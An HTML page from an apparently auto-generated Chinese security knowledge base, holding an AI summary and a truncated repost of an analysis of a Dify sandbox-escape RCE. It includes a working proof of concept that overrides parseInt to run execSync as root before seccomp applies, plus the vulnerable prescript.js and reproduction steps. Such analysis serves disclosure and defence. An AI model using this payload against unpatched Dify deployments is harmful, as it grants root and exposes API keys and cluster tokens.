@@ -1,0 +1,281 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Dify 沙箱逃逸漏洞 RCE（远程代码执行）分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>Dify 沙箱逃逸漏洞 RCE（远程代码执行）分析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：Dify 沙箱逃逸漏洞 RCE 分析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-13
+ · 作者：1341025112991831 · <a href="https://xz.aliyun.com/news/91160" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">【攻击事件背景】
+Dify 是一款开源的 LLM 应用开发平台，其“代码节点”功能允许用户在工作流/智能体中执行自定义 JavaScript 代码，由独立组件 dify-sandbox 负责隔离执行。该漏洞（阿里云漏洞库评分 9.8，经 Huntr 平台披露）源于 dify-sandbox 在执行用户提供的 JavaScript 代码时，未能在安全限制生效之前对用户代码进行充分隔离。攻击者可通过重写全局函数（如 parseInt），在沙箱安全限制（seccomp 降权）生效前执行任意系统命令，实现沙箱逃逸并获得宿主机 root 权限，进而窃取 API 密钥、内部服务器地址、K8s token 等敏感信息。影响范围为 dify-sandbox 版本低于 0.2.11。
+
+【时间线】
+T0：沙箱启动，Go 服务加载内置 prescript.js 模板；
+T1：攻击者通过代码节点提交包含恶意 parseInt 函数声明的用户代码；
+T2：nodejs.go 的 InitializeEnvironment() 将 prescript.js 与用户代码直接字符串拼接为最终脚本；
+T3：Node.js 进程执行拼接后脚本，加载 koffi 与 nodejs.so（负责降权的 C++ 共享库）；
+T4：编译阶段发生函数声明提升，用户自定义 parseInt 覆盖原生全局函数；
+T5：prescript.js 调用 parseInt(argv[2]) 解析 UID/GID，实际触发用户恶意函数，execSync 以 root 权限执行系统命令（RCE 发生点）；
+T6：difySeccomp(uid, gid, ...) 才被调用施加 seccomp 限制——为时已晚，恶意代码已执行完毕。
+
+【攻击原理】
+1. 不安全的代码组织方式：Go 编写的 Runner（nodejs.go）未使用安全的沙箱上下文（如 vm.runInContext），而是采用简单字符串拼接，最终代码 = prescript.js + 用户代码，两者共享同一全局作用域，完全没有隔离；
+2. 执行顺序缺陷：prescript.js 中先调用 parseInt 解析 uid/gid，之后才调用 difySeccomp 施加 seccomp 沙箱限制，存在安全边界生效前的“窗口期”；
+3. JavaScript 函数声明提升：函数声明具有最高提升优先级，JS 引擎在执行任何代码前会扫描整个作用域，将所有 function 声明提升到全局作用域顶部，用户代码中声明的 function parseInt() 在编译阶段即覆盖原生 parseInt；
+4. 三者叠加：prescript.js 执行 const uid = parseInt(argv[2]) 时实际调用的是用户恶意函数，此时 seccomp 尚未生效、进程仍以 root 运行，恶意函数通过 require(&#39;child_process&#39;).execSync 执行任意系统命令，完成沙箱逃逸与 RCE。
+
+【攻击详情】
+- POC 结构：在代码节点中定义 function main() 返回执行结果用于展示效果；同时定义 function parseInt()，内部 require(&#39;child_process&#39;) 并 execSync(&#39;ls -la /&#39;) 列出根目录，最后 return 0 伪装成正常 parseInt 返回值以避免报错、维持流程正常运转；
+- 复现环境：通过 docker compose 单独启动低于 0.2.11 版本的 sandbox 容器，在 Dify 中创建包含代码执行节点的工作流并注入逃逸代码即可复现；
+- 危害后果：攻击者获得宿主机 root 权限，可执行任意命令，窃取 API 密钥、内部服务器地址、K8s token 等敏感凭据，并可能以此为跳板进一步渗透云原生环境；
+- 修复方案：官方 commit（a0c74d3）调整执行顺序，确保 difySeccomp 安全限制在用户代码执行前调用，彻底消除沙箱生效前的“窗口期”。
+
+【攻击特征】
+1. 语言特性利用型漏洞：利用 JavaScript 函数声明提升等语言机制而非内存破坏，属于逻辑/时序缺陷型沙箱逃逸，无需传统漏洞利用原语；
+2. 载荷伪装隐蔽：恶意载荷伪装为常见全局函数 parseInt，返回合法值 0 使流程无报错继续执行，具备一定隐蔽性；
+3. 时序类安全边界绕过：安全边界（seccomp 降权）与用户代码执行顺序颠倒，本质是“先执行后限制”的窗口期问题（TOCTOU 类）；
+4. AI 平台攻击面：攻击入口为 LLM 应用平台（Dify）面向用户开放的代码执行节点（工作流/智能体能力），属于 AI 应用/Agent 平台基础设施攻击面，与 n8n 等同类平台的沙箱逃逸问题同属一类；
+5. 高危影响：CVSS 9.8 分，直接获得 root 权限并可获取 K8s token 等云环境凭据，危害极大。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-21T09:55:51</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>Dify 沙箱逃逸漏洞 RCE 分析</p>
+    <div class="analysis" style="white-space:pre-wrap;">Dify 沙箱逃逸漏洞 RCE 分析
+前言
+社区上还没有人分析过Dify的沙箱逃逸，n8n的分析了很多，今天来分析分析dify的，而且阿里云漏洞库给到了9.8的评分
+​
+漏洞描述
+Dify是一款开源的LLM应用开发平台。在Dify的
+代码节点
+功能中，允许用户执行自定义的 JavaScript 代码。该漏洞是由于 Dify 沙箱（dify-sandbox）在执行用户提供的 JavaScript 代码时，未能在安全限制生效之前对用户代码进行充分的隔离。攻击者可以通过在 JavaScript 代码中重写全局函数（例如
+parseInt
+），在沙箱安全限制（如 seccomp）生效之前执行任意系统命令，从而实现沙箱逃逸并获得宿主机 root 权限，进而获取敏感信息（如 API 密钥、内部服务器地址、K8s token）。
+环境搭建
+沙盒版本低于 0.2.11 就好了
+在 docker 文件里面修改一下，这个不需要修改整个 dify
+复现起来比较方便
+➜  docker git:(main) ✗ docker compose up -d --no-deps sandbox
+[+] Running 11/11
+ ✔ sandbox Pulled                                                         44.1s 
+   ✔ d847ad1879f2 Pull complete                                            1.0s 
+   ✔ 9c0f986d4b80 Pull complete                                            2.5s 
+   ✔ 0947c264eb8a Pull complete                                           27.2s 
+   ✔ 24dc187bd6b6 Pull complete                                           35.2s 
+   ✔ 1cd341a07216 Pull complete                                            2.6s 
+   ✔ 14c9d9d19932 Pull complete                                           26.8s 
+   ✔ ae93d1213b63 Pull complete                                           27.7s 
+   ✔ 35112eadc4ad Pull complete                                           27.8s 
+   ✔ 0c5b0e483f14 Pull complete                                            3.6s 
+   ✔ b0e793b112f0 Pull complete                                            2.6s 
+[+] Running 1/1
+ ✔ Container docker-sandbox-1  Started
+只重启 sandbox
+漏洞复现
+POC
+function main() {
+    return { result: data }; // 将结果返回给用户（展示执行效果）
+}
+
+// 覆盖全局 parseInt 函数
+function parseInt() {
+    const { execSync } = require(&#39;child_process&#39;); // 引入子进程模块
+    data = execSync(&#34;ls -la /&#34;, { encoding: &#34;utf8&#34; }); // 执行命令：列出根目录文件
+    return 0; // 伪装成正常 parseInt 的返回值（避免报错）
+}
+写一个代码执行的工作流
+节点加入逃逸代码
+成功
+漏洞分析
+根据 Huntr 披露的细节
+漏洞的根源在于 Go 语言编写的 Runner (nodejs.go) 如何处理用户代码。它没有使用安全的沙箱上下文（如 vm.runInContext），而是采用了简单的字符串拼接
+prescript.js
+// prescript.js - 沙箱初始化脚本
+const argv = process.argv
+const koffi = require(&#39;koffi&#39;)
+const lib = koffi.load(&#39;./var/sandbox/sandbox-nodejs/nodejs.so&#39;)
+const difySeccomp = lib.func(&#39;void DifySeccomp(int, int, bool)&#39;)
+
+// 漏洞点：parseInt 在 difySeccomp 之前被调用
+const uid = parseInt(argv[2])  // ← 调用 parseInt
+const gid = parseInt(argv[3])  // ← 调用 parseInt
+const options = JSON.parse(argv[4])
+
+difySeccomp(uid, gid, options[&#39;enable_network&#39;])  // ← 后生效
+这样的顺序有什么问题呢？梳理清楚执行顺序
+问题 1：parseInt 是 JavaScript 全局函数，可以被用户代码覆盖
+问题 2：parseInt 在 difySeccomp 之前被调用
+问题 3：用户代码拼接在 prescript.js 之后，会在 parseInt 调用前执行
+nodejs.go
+```go
+package sandbox
+
+import (
+    &#34;fmt&#34;
+)
+
+func (p *NodeJsRunner) InitializeEnvironment(code string, preload string, root_path string) (string, error) {
+    if !checkLibAvalable() {
+        releaseLibBinary()
+    }
+
+    // prescript.js 的内容（从嵌入的文件系统读取）
+    node_sandbox_file := string(nodejs_sandbox_fs)
+
+    if preload != &#34;&#34; {
+        node_sandbox_file = fmt.Sprintf(&#34;%s\n%s&#34;, preload, node_sandbox_file)
+    }
+
+    // 🔴 关键：直接拼接用户代码
+    // 最终代码 = prescript.js + 用户代码
+    code = node_sandb
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
